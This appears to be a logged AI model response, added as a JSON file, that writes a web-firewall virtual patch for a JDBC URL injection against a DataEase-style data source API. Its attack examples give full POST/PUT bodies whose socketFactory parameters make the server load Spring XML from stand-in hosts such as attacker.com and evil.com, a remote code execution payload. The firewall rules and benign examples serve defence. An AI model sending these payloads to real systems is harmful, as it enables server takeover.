@@ -1,0 +1,224 @@
+{
+ "request_sha256": "5798b30fc0d593d6fb55dce6645a63aaa51713f480e555531de985504e548baf",
+ "model_requested": "nvidia/nemotron-3-ultra-550b-a55b",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "role": "model",
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "spec": {
+          "vuln_class": "command_injection",
+          "capability": "Attacker configures an H2 data source with a non-H2 JDBC URL (e.g., Redshift) containing socketFactory/socketFactoryArg parameters that trigger Spring XML context loading from a remote attacker-controlled URL, achieving RCE.",
+          "invariant": "When the data source type is H2, the JDBC URL must start with 'jdbc:h2' (case-insensitive). The exploit uses socketFactory and socketFactoryArg parameters to achieve RCE.",
+          "attacker_inputs": "Data source configuration endpoint(s) accepting H2 type. Attacker sends JSON with driver=com.amazon.redshift.jdbc42.Driver and jdbcUrl=jdbc:redshift://...socketFactory=org.springframework.context.support.FileSystemXmlApplicationContext&socketFactoryArg=http://attacker/exp.xml (or similar ClassPathXmlApplicationContext). The code reads the jdbcUrl field (getJdbcUrl()).",
+          "legitimate_traffic": "Authenticated users configuring genuine H2 data sources with URLs like jdbc:h2:mem:test, jdbc:h2:file:/data/db, jdbc:h2:tcp://localhost:9092/mydb, etc. Legitimate non-H2 data source configurations (MySQL, PostgreSQL, etc.) also send jdbcUrl but with their own prefixes and without socketFactory/socketFactoryArg parameters.",
+          "surface_scope": "global_middleware",
+          "methods": [
+           "POST",
+           "PUT",
+           "PATCH"
+          ],
+          "input_locations": [
+           "json_body"
+          ],
+          "fix_kind": "validates_or_escapes_input"
+         },
+         "rules": [
+          {
+           "rationale": "The fix in H2.java adds a check that getJdbcUrl().startsWith('jdbc:h2'). Since the exact H2 configuration route is not identified in the advisory or fix, we apply a targeted rule globally that blocks the known exploit pattern: a jdbcUrl parameter containing 'socketFactory' or 'socketFactoryArg' (case-insensitive) while NOT starting with 'jdbc:h2'. This catches the Redshift driver substitution RCE without affecting legitimate H2 configs (which lack socketFactory) or legitimate non-H2 configs (which lack socketFactory).",
+           "methods": [
+            "POST",
+            "PUT",
+            "PATCH"
+           ],
+           "path_match": "any",
+           "path": "/",
+           "conditions": [
+            {
+             "target": "ARGS:jdbcUrl",
+             "operator": "rx",
+             "value": "socketFactory",
+             "negate": false,
+             "transforms": [
+              "lowercase",
+              "urlDecodeUni"
+             ]
+            },
+            {
+             "target": "ARGS:jdbcUrl",
+             "operator": "rx",
+             "value": "^jdbc:h2",
+             "negate": true,
+             "transforms": [
+              "lowercase",
+              "urlDecodeUni"
+             ]
+            }
+           ]
+          },
+          {
+           "rationale": "Also block the socketFactoryArg parameter variant used in the exploit.",
+           "methods": [
+            "POST",
+            "PUT",
+            "PATCH"
+           ],
+           "path_match": "any",
+           "path": "/",
+           "conditions": [
+            {
+             "target": "ARGS:jdbcUrl",
+             "operator": "rx",
+             "value": "socketFactoryArg",
+             "negate": false,
+             "transforms": [
+              "lowercase",
+              "urlDecodeUni"
+             ]
+            },
+            {
+             "target": "ARGS:jdbcUrl",
+             "operator": "rx",
+             "value": "^jdbc:h2",
+             "negate": true,
+             "transforms": [
+              "lowercase",
+              "urlDecodeUni"
+             ]
+            }
+           ]
+          }
+         ],
+         "attack_examples": [
+          {
+           "method": "POST",
+           "target": "/api/datasource",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"dataBase\":\"\",\"driver\":\"com.amazon.redshift.jdbc42.Driver\",\"jdbcUrl\":\"jdbc:redshift://127.0.0.1:6666/testdb;socketFactory=org.springframework.context.support.FileSystemXmlApplicationContext;socketFactoryArg=http://127.0.0.1:5525/exp.xml\",\"urlType\":\"jdbcUrl\",\"sshType\":\"password\",\"extraParams\":\"\",\"username\":\"\",\"password\":\"\",\"host\":\"\",\"authMethod\":\"\",\"port\":0,\"initialPoolSize\":5,\"minPoolSize\":5,\"maxPoolSize\":5,\"queryTimeout\":30,\"connectionType\":\"sid\",\"jdbc\":\"jdbc:redshift://127.0.0.1:5432/test/?socketFactory=org.springframework.context.support.ClassPathXmlApplicationContext&socketFactoryArg=http://172.16.76.225:5525/exp.xml&\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/v1/datasource",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"jdbcUrl\":\"jdbc:redshift://attacker.com:5439/db?socketFactory=org.springframework.context.support.FileSystemXmlApplicationContext&socketFactoryArg=http://attacker.com/exp.xml\"}"
+          },
+          {
+           "method": "PUT",
+           "target": "/api/datasource/123",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"jdbcUrl\":\"jdbc:mysql://evil.com:3306/db?socketFactory=org.springframework.context.support.ClassPathXmlApplicationContext&socketFactoryArg=http://evil.com/payload.xml\"}"
+          }
+         ],
+         "benign_examples": [
+          {
+           "method": "POST",
+           "target": "/api/datasource",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"jdbcUrl\":\"jdbc:h2:mem:testdb\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/v1/datasource",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"jdbcUrl\":\"jdbc:h2:file:/opt/dataease/h2db\"}"
+          },
+          {
+           "method": "PUT",
+           "target": "/api/datasource/456",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"jdbcUrl\":\"jdbc:h2:tcp://localhost:9092/mydatabase\"}"
+          },
+          {
+           "method": "PATCH",
+           "target": "/api/datasource/h2",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"jdbcUrl\":\"jdbc:h2:~/test\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/datasource",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"jdbcUrl\":\"jdbc:mysql://localhost:3306/mydb\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/datasource",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"jdbcUrl\":\"jdbc:postgresql://localhost:5432/mydb\"}"
+          }
+         ]
+        },
+        "id": "call-d1dc5f83-c3c1-4ef7-9d1a-f18028954fc9"
+       }
+      }
+     ]
+    }
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 9399,
+   "candidatesTokenCount": 4741,
+   "thoughtsTokenCount": 3169
+  },
+  "modelVersion": "nvidia/nemotron-3-ultra-550b-a55b"
+ }
+}
